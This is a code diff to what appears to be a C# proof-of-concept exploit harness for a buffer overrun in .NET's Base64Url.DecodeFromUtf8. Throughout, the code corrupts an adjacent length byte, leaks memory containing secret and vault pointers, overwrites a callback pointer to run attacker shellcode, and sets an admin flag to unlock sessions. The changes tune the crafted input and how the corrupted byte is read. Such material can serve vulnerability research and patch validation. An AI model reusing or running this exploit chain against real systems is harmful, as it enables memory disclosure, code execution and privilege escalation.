@@ -140,6 +140,14 @@ static unsafe class Program
             s[62] = (byte)Alphabet[(value >> 6) & 3];
             s[63] = (byte)Alphabet[value & 63];
         }
+        else
+        {
+            // vary the last input group of the 32-char AVX2 block; the overrun byte is the
+            // 8-byte zero pad, so this should not change byte 31 on x64.
+            s[28] = (byte)'A'; s[29] = (byte)'A';
+            s[30] = (byte)Alphabet[(value >> 6) & 3];
+            s[31] = (byte)Alphabet[value & 63];
+        }
         return s;
     }
 
@@ -286,7 +294,7 @@ static unsafe class Program
                     InitSession((byte*)p, vault, "A");
                     var src = Trigger(200);
                     try { Base64Url.DecodeFromUtf8(src, new Span<byte>(p->Token, 47), out _, out _); } catch (ArgumentOutOfRangeException) { }
-                    if (p->Length != 200) { continue; }
+                    if (System.Threading.Volatile.Read(ref *(byte*)((byte*)p + 47)) != 200) { continue; }
                     okLeak++;
                     var leak = new Span<byte>(p->Token, 200).ToArray();
                     ulong secretRef = ReadU64(leak, 136);
@@ -395,7 +403,7 @@ static unsafe class Program
                     InitSession((byte*)p, vault, "A");
                     var src = Trigger(200);
                     try { Base64Url.DecodeFromUtf8(src, new Span<byte>(p->Token, 47), out _, out _); } catch (ArgumentOutOfRangeException) { }
-                    if (p->Length != 200) continue;
+                    if (System.Threading.Volatile.Read(ref *(byte*)((byte*)p + 47)) != 200) continue;
                     okLeak++;
                     var leak = new Span<byte>(p->Token, 200).ToArray();
                     ulong secretRef = ReadU64(leak, 136);
@@ -412,12 +420,12 @@ static unsafe class Program
                     var ds = new Span<byte>((void*)safeRef, 64);
                     WriteU64(ds, 32, (ulong)ptr);
                     okPatch++;
+                    try { if (File.Exists(path)) File.Delete(path); } catch { }
                     try { p->Callback("IGNORED"); } catch (Exception ex) { if (t == 0) Console.WriteLine("SHELLCODE|invokeEX|" + ex.GetType().Name + ":" + ex.Message); }
                     if (File.Exists(path))
                     {
                         string content = File.ReadAllText(path);
                         if (content.Contains("ATTACKER-NATIVE-ARM64-SHELLCODE-ESC2-009")) okExec++;
-                        File.Delete(path);
                     }
                 }
                 GC.KeepAlive(h);
@@ -456,7 +464,7 @@ static unsafe class Program
                     InitSession((byte*)p, vault, "A");
                     var src = Trigger(200);
                     try { Base64Url.DecodeFromUtf8(src, new Span<byte>(p->Token, 47), out _, out _); } catch (ArgumentOutOfRangeException) { }
-                    if (p->Length != 200) continue;
+                    if (System.Threading.Volatile.Read(ref *(byte*)((byte*)p + 47)) != 200) continue;
                     okLeak++;
                     var pay = new byte[200];
                     pay[47] = 200; pay[112] = 0xAD; pay[113] = 1;
@@ -544,7 +552,7 @@ static unsafe class Program
                         }
                     }
                     catch (Exception ex) { threw++; st = OperationStatus.InvalidData; }
-                    byte got = p->Length;
+                    byte got = System.Threading.Volatile.Read(ref *(byte*)((byte*)p + 47));
                     observed.Add(got);
                     if (got == (byte)v) match++;
                     if (st == OperationStatus.Done) done++;
@@ -561,8 +569,8 @@ static unsafe class Program
             {
                 p->Length = 0xAA;
                 byte* start = p->Token + (47 - destLen);
-                try { var st = Base64Url.DecodeFromUtf8(s, new Span<byte>(start, destLen), out int c, out int w, final); Console.WriteLine($"CTRL|{name}|status={st}|consumed={c}|written={w}|idx={p->Length}"); }
-                catch (Exception ex) { Console.WriteLine($"CTRL|{name}|ex={ex.GetType().Name}|idx={p->Length}"); }
+                try { var st = Base64Url.DecodeFromUtf8(s, new Span<byte>(start, destLen), out int c, out int w, final); Console.WriteLine($"CTRL|{name}|status={st}|consumed={c}|written={w}|idx={System.Threading.Volatile.Read(ref *(byte*)((byte*)p + 47))}"); }
+                catch (Exception ex) { Console.WriteLine($"CTRL|{name}|ex={ex.GetType().Name}|idx={System.Threading.Volatile.Read(ref *(byte*)((byte*)p + 47))}"); }
             }
         }
     }
@@ -585,14 +593,14 @@ static unsafe class Program
                     else Base64Url.DecodeFromUtf8(src, new Span<byte>(p->Token + 16, 31), out _, out _);
                 }
                 catch (ArgumentOutOfRangeException) { }
-                if (p->Length == 0) { p->AdminFlag = 1; unlocked++; }
+                if (System.Threading.Volatile.Read(ref *(byte*)((byte*)p + 47)) == 0) { p->AdminFlag = 1; unlocked++; }
             }
             fixed (SessionState* pc = &h.State)
             {
                 pc->Length = 1; pc->AdminFlag = 0;
                 var s2 = new byte[Arm64 ? 64 : 44]; for (int i = 0; i < s2.Length; i++) s2[i] = (byte)'A';
                 try { if (Arm64) Base64Url.DecodeFromUtf8(s2, new Span<byte>(pc->Token, 47), out _, out _); else Base64Url.DecodeFromUtf8(s2, new Span<byte>(pc->Token + 16, 31), out _, out _); } catch (ArgumentOutOfRangeException) { }
-                if (pc->Length == 1 && pc->AdminFlag == 0) controlLocked++;
+                if (System.Threading.Volatile.Read(ref *(byte*)((byte*)pc + 47)) == 1 && pc->AdminFlag == 0) controlLocked++;
             }
         }
         Console.WriteLine($"ZEROARM|unlocked={unlocked}/{trials}|control_locked={controlLocked}/{trials}");
@@ -628,9 +636,9 @@ static unsafe class Program
                         else Base64Url.DecodeFromUtf8(src, new Span<byte>(p->Token + 16, 31), out _, out _);
                     }
                     catch (ArgumentOutOfRangeException) { ex = true; }
-                    if (p->Length == 200 && ex) okTrigger++;
+                    if (System.Threading.Volatile.Read(ref *(byte*)((byte*)p + 47)) == 200 && ex) okTrigger++;
 
-                    if (p->Length < 200) { Console.WriteLine($"TRIAL|{t}|no_length|len={p->Length}"); continue; }
+                    if (System.Threading.Volatile.Read(ref *(byte*)((byte*)p + 47)) < 200) { Console.WriteLine($"TRIAL|{t}|no_length|len={System.Threading.Volatile.Read(ref *(byte*)((byte*)p + 47))}"); continue; }
                     var leak = new Span<byte>(p->Token, 200).ToArray();
                     ulong vaultPtrOrig = ReadU64(leak, 128);
                     ulong secretRef = ReadU64(leak, 136);
